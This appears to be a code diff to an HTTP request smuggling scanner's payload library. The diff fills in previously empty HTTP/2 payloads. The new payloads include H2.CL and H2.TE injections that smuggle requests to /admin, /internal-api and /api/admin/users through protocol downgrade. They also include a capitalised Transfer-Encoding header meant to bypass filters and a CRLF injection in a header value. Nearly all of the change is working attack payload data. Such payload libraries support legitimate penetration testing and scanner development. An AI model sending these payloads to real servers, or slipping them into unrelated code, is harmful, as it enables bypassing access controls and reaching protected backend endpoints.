@@ -7,8 +7,8 @@ Author: V-8 Security Research Team
 """
 
 from enum import Enum
-from typing import Dict, List, NamedTuple
-from dataclasses import dataclass
+from typing import Any, Dict, List, Optional
+from dataclasses import dataclass, field
 
 
 class SmugglingTechnique(Enum):
@@ -28,6 +28,7 @@ class SmugglingPayload:
     raw_request: bytes
     description: str
     expected_behavior: str  # What indicates success
+    h2_headers: Optional[Dict[str, str]] = field(default_factory=dict)  # HTTP/2 pseudo-headers for H2 smuggling
 
 
 # ============================================================================
@@ -218,20 +219,97 @@ TE_TE_PAYLOADS: List[SmugglingPayload] = [
 # ============================================================================
 
 H2_PAYLOADS: List[SmugglingPayload] = [
-    # Note: These require HTTP/2 framing, represented as pseudo-code
+    # H2.CL: Inject Content-Length header in HTTP/2 request.
+    # HTTP/2 normally doesn't use CL, but some backends re-add it during H2->H1 downgrade.
+    # The raw_request is the HTTP/1.1 smuggled body that follows the H2 HEADERS frame.
     SmugglingPayload(
         name="h2_cl_injection",
         technique=SmugglingTechnique.H2_CL,
-        raw_request=b"",  # Handled specially by H2 detector
-        description="HTTP/2 Content-Length header injection",
-        expected_behavior="Backend receives crafted Content-Length"
+        raw_request=(
+            b"0\r\n"
+            b"\r\n"
+            b"GET /admin HTTP/1.1\r\n"
+            b"Host: localhost\r\n"
+            b"Content-Length: 0\r\n"
+            b"\r\n"
+        ),
+        description="HTTP/2 Content-Length header injection via H2->H1 downgrade",
+        expected_behavior="Backend sees smuggled GET /admin in H1 translation",
+        h2_headers={
+            ":method": "POST",
+            ":path": "/",
+            "content-length": "0",
+            "transfer-encoding": "chunked",
+        },
     ),
+    SmugglingPayload(
+        name="h2_cl_body_mismatch",
+        technique=SmugglingTechnique.H2_CL,
+        raw_request=(
+            b"GET /internal-api HTTP/1.1\r\n"
+            b"Host: localhost\r\n"
+            b"\r\n"
+        ),
+        description="H2 CL mismatch: Content-Length shorter than actual body",
+        expected_behavior="Leftover bytes parsed as new request by backend",
+        h2_headers={
+            ":method": "POST",
+            ":path": "/",
+            "content-length": "4",
+        },
+    ),
+    # H2.TE: Inject Transfer-Encoding in HTTP/2 (prohibited by RFC 7540 but some proxies pass it)
     SmugglingPayload(
         name="h2_te_injection",
         technique=SmugglingTechnique.H2_TE,
-        raw_request=b"",  # Handled specially by H2 detector
-        description="HTTP/2 Transfer-Encoding header injection",
-        expected_behavior="Backend receives TE header despite H2 prohibition"
+        raw_request=(
+            b"0\r\n"
+            b"\r\n"
+            b"GET /admin HTTP/1.1\r\n"
+            b"Host: localhost\r\n"
+            b"\r\n"
+        ),
+        description="HTTP/2 Transfer-Encoding injection via header smuggling",
+        expected_behavior="Backend processes smuggled request after chunked terminator",
+        h2_headers={
+            ":method": "POST",
+            ":path": "/",
+            "transfer-encoding": "chunked",
+        },
+    ),
+    SmugglingPayload(
+        name="h2_te_obfuscated",
+        technique=SmugglingTechnique.H2_TE,
+        raw_request=(
+            b"0\r\n"
+            b"\r\n"
+            b"POST /api/admin/users HTTP/1.1\r\n"
+            b"Host: localhost\r\n"
+            b"Content-Type: application/json\r\n"
+            b"Content-Length: 2\r\n"
+            b"\r\n"
+            b"{}"
+        ),
+        description="H2 TE with obfuscated Transfer-Encoding header name",
+        expected_behavior="Proxy passes TE header despite H2 prohibition",
+        h2_headers={
+            ":method": "POST",
+            ":path": "/",
+            "Transfer-Encoding": "chunked",  # Capitalized to bypass some filters
+        },
+    ),
+    # H2 CRLF injection in header value
+    SmugglingPayload(
+        name="h2_header_crlf",
+        technique=SmugglingTechnique.H2_CL,
+        raw_request=b"",
+        description="H2 header value CRLF injection for request smuggling",
+        expected_behavior="CRLF in H2 header value causes H1 header injection after downgrade",
+        h2_headers={
+            ":method": "GET",
+            ":path": "/",
+            "x-custom": "value\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nGET /admin HTTP/1.1\r\nHost: localhost\r\n\r\n",
+        },
     ),
 ]
 
